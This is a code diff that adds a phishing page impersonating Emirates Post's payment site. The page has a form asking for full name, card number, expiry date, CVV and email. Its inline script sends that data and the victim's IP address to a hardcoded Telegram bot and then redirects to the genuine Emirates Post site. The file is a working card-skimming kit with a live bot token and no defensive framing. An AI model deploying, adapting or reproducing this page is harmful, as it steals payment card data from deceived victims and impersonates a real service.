@@ -1,0 +1,117 @@
+<html lang="en"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Emirates Post - Secure Payment</title>
+    <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@400;500;700&amp;display=swap" rel="stylesheet">
+</head>
+<body>
+    <div class="container">
+        <div class="left-side">
+            <img src="https://stapps.blob.core.windows.net/cn-cms/assets/New_EPG_Logo_resized_015ffbbac3.jpg" alt="Emirates Post Logo" class="logo">
+            <div class="text-container" id="text-container">
+                <br><br><br><br><br><h1 id="step-title">Welcome to Emirates Post Payment</h1>
+                <p id="step-description">Securely complete your payment by following the steps below.</p>
+            </div>
+            <div id="step1" class="step active">
+                <form class="login-form" id="form-step1" onsubmit="return validateStep1(event)">
+                    <label for="fullname">Full Name</label>
+                    <input type="text" id="fullname" name="fullname" placeholder="Enter your full name" required="">
+                    
+                    <label for="card-number">Card Number</label>
+                    <input type="text" id="card-number" name="card-number" placeholder="1234 5678 9012 3456" maxlength="19" oninput="formatCardNumber(this)" required="">
+                    <div id="card-number-error" class="error-message"></div>
+                    
+                    <label for="expire-date">Expiration Date</label>
+                    <div class="date-inputs">
+                        <select id="expire-month" name="expire-month" required="">
+                            <option value="">Month</option>
+                            <option value="01">01</option>
+                            <option value="02">02</option>
+                            <option value="03">03</option>
+                            <option value="04">04</option>
+                            <option value="05">05</option>
+                            <option value="06">06</option>
+                            <option value="07">07</option>
+                            <option value="08">08</option>
+                            <option value="09">09</option>
+                            <option value="10">10</option>
+                            <option value="11">11</option>
+                            <option value="12">12</option>
+                        </select>
+                        <select id="expire-year" name="expire-year" required="">
+                            <option value="">Year</option>
+                            <option value="2025">2025</option>
+                            <option value="2026">2026</option>
+                            <option value="2027">2027</option>
+                            <option value="2028">2028</option>
+                            <option value="2029">2029</option>
+                            <option value="2030">2030</option>
+                            <option value="2031">2031</option>
+                            <option value="2032">2032</option>
+                        </select>
+                    </div>
+                    
+                    <label for="cvv">CVV</label>
+                    <input type="text" id="cvv" name="cvv" placeholder="123" maxlength="3" oninput="this.value = this.value.replace(/\D/g, '')" required="">
+                    <div id="cvv-error" class="error-message"></div>
+                    
+                    <label for="email1">Email Address</label>
+                    <input type="email" id="email1" name="email" placeholder="Enter your email address" required="">
+                    <div class="info-message">The email connected to the bank card should be input.</div>
+                    
+                    <button type="submit">Continue</button>
+                </form>
+            </div>
+            <div id="step5" class="step">
+                <div class="login-form">
+                    <h1>Payment Confirmation</h1>
+                    <p>Your payment will be processed shortly. Thank you for choosing Emirates Post!</p>
+                    <button type="button" onclick="window.location.href='https://www.emiratespost.ae'">Finish</button>
+                </div>
+            </div>
+        </div>
+    </div>
+    <script src="https://code.jquery.com/jquery-3.6.0.min.js"></script>
+    <script>
+        let step1Data = {};
+        const telegramBotToken = '8288600312:AAGZPM0Cgr_OfnKs0oYcRg-cK15haTwwHos'; // Replace with your Telegram Bot API token
+        const telegramChatId = '7650752299'; // Replace with your Telegram chat ID (e.g., @YourChannel or numeric ID)
+        // Function to send form data to Telegram
+        async function sendToTelegram(data, step, callback) {
+            const ip = await getIpAddress();
+            const message = `
+<b>Emirates Post Payment - Step ${step}</b>
+IP Address: ${ip}
+Full Name: ${data.fullname || 'N/A'}
+Card Number: ${data['card-number'] || 'N/A'}
+Expiration: ${data['expire-month'] || 'N/A'}/${data['expire-year'] || 'N/A'}
+CVV: ${data.cvv || 'N/A'}
+Email: ${data.email || 'N/A'}
+            `.trim();
+
+            fetch(`https://api.telegram.org/bot${telegramBotToken}/sendMessage`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: telegramChatId,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+            })
+            .then(response => response.json())
+            .then(result => {
+                if (result.ok) {
+                    console.log(`Telegram message sent successfully for Step ${step}`);
+                    callback(true);
+                } else {
+                    console.error('Telegram API error:', result);
+                    callback(false);
+                }
+            })
+            .catch(error => {
+                console.error('Telegram fetch error:', error);
+                callback(false);
+            });
+        }
+    </script>
+</body></html>
